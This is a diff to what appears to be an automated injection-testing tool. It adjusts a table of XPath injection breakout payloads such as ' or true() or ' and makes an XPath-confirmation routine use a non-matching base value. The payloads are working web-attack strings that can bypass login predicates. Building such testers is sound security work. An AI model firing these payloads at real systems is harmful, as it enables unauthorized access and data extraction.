@@ -68,13 +68,14 @@ _BREAKOUT_TABLE = (
     ("') or 1=1 or ('",                        "') and 1=2 and ('",                   "') or ",          " or ('"),
     # -- single-quoted string (suffix absorbs trailing quote; predicate decisive when original value unmatched)
     ("' or '1'='1",                            "' and '1'='2",                        "' or ",           " and '1'='1"),
-    ("' or true() or '",                       "' and false() and '",                 "' or ",           " and '1'='1"),
-    ("' or 1=1 or '",                          "' and 1=2 and '",                     "' or ",           " and '1'='1"),
+    # (or predicate followed by further 'and' conditions, e.g. [name='<input>' and pass='..'])
+    ("' or true() or '",                       "' and false() and '",                 "' or ",           " or '"),
+    ("' or 1=1 or '",                          "' and 1=2 and '",                     "' or ",           " or '"),
     # -- AND context (single-quoted) -------------------------------------------------------------------------
     ("' and '1'='1",                           "' and '1'='2",                        "' and ",          " and '1'='1"),
     # -- double-quoted string (suffix absorbs trailing quote) -------------------------------------------------
     ('" or "1"="1',                            '" and "1"="2',                        '" or ',           ' and "1"="1'),
-    ('" or true() or "',                       '" and false() and "',                 '" or ',           ' and "1"="1'),
+    ('" or true() or "',                       '" and false() and "',                 '" or ',           ' or "'),
     # -- double-quoted function-argument ---------------------------------------------------------------------
     ('") or true() or ("',                     '") and false() and ("',               '") or ',          ' or ("'),
     # -- union wildcard (detection-only, no extraction) ------------------------------------------------------
@@ -290,7 +291,11 @@ def _xpathConfirm(place, parameter, original, boundary):
     """Confirm the injection context actually evaluates XPath, not SQL. The `' or '1'='1` break-out
     family is IDENTICAL to classic SQL injection, so without a positive XPath-only proof a SQL-
     injectable parameter would false-positive as XPath. Try the whole battery (wrapped in the SAME
-    verified boundary); ANY member that flips true/false proves an XPath parser."""
+    verified boundary); ANY member that flips true/false proves an XPath parser.
+
+    Note: an OR-style boundary needs a non-matching base (just like the extraction), as otherwise the
+    original value that matches something (i.e. the usual case) keeps both sides true."""
+    original = _extractionBase(original, boundary)
     for truePred, falsePred in _XPATH_PREDICATES:
         truePayload = _makePayload(original, boundary, truePred)
         falsePayload = _makePayload(original, boundary, falsePred)
